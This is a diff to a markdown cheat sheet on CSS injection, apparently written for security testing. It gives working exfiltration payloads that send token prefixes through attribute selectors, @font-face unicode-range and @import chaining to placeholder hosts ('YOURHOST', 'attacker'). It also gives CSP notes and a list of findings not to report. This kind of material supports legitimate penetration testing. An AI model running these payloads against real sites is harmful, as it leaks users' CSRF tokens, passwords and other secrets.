@@ -8,12 +8,12 @@ metadata:
 # CSS Injection
 
 ## Shortcut
-When you can inject CSS but not JS, leak secrets with attribute selectors that trigger a background-image request on match. Brute-force a token char-by-char with `[value^="a"]`, exfiltrating each prefix to your server. Use `@import` chaining (SIC) to avoid reloads, `@font-face unicode-range` as a char-presence oracle, and `attr()`+`image-set()` to read an input value directly.
+When you can inject CSS but not JS, leak secrets with attribute selectors that trigger a background-image request on match. Brute-force a token char-by-char with `[value^="a"]`, exfiltrating each prefix to your server. Use `@import` chaining (SIC) to avoid reloads, `@font-face unicode-range` as a char-presence oracle.
 
 ## Detection
 - Inject `*{background:url(//YOURHOST/hit)}` — a hit on your server confirms CSS executes.
+- Look at the CSP first: `style-src` must take your CSS, `img-src` or `font-src` must let the request out (csp-bypass).
 - Confirm you can target a secret element: `input[name=csrf][value^="a"]{...}` fires only when the prefix matches.
-- False positives: injected CSS that's sanitized/escaped, or a value in a hidden input you can't style (use a sibling selector instead).
 
 ## Payloads
 Steal token prefix-by-prefix (loop a->z0-9, extend on each hit):
@@ -35,10 +35,7 @@ Blind exfil via import chaining (no reload):
 @font-face{font-family:p;src:url(//attacker/?A);unicode-range:U+0041}
 #secret{font-family:p}
 ```
-Read a value directly (`attr()`+`image-set`, cross-origin stylesheet):
-```css
-input[name="password"]{background:image-set(attr(value))}   /* -> GET /<value> */
-```
+`image-set(attr(value))` no longer sends a request in current Chrome: read values with the selectors above.
 
 ## Bypasses
 - JS blocked by CSP but `style-src` allows inline/import -> CSS exfil still works.
@@ -47,7 +44,15 @@ input[name="password"]{background:image-set(attr(value))}   /* -> GET /<value> *
 
 ## Escalation & Impact
 - Exfiltrate CSRF token -> chain into CSRF/ATO; exfiltrate PII, PINs, OAuth tokens, 2FA secrets shown on the page.
-- Demonstrate by recovering one real secret value end-to-end.
+
+## Proof
+- One real value of your own test account, such as its CSRF token, rebuilt from the requests at your host.
+- Then what it opens: with the token, one harmless change (cross-site-request-forgery).
+
+## Do not report
+- `[value^=]` on a field the user types into: it reads the attribute in the HTML, not what was typed, unless the app writes it back.
+- A rule on a hidden input itself: it sends nothing. Use a sibling (`+ *`) or `:has()`.
+- Changed colours or a moved button, with nothing read and no wrong click caused.
 
 ## Tools
 - [blind-css-exfiltration](https://github.com/hackvertor/blind-css-exfiltration), [sic](https://github.com/d0nutptr/sic), [fontleak](https://github.com/adrgs/fontleak).
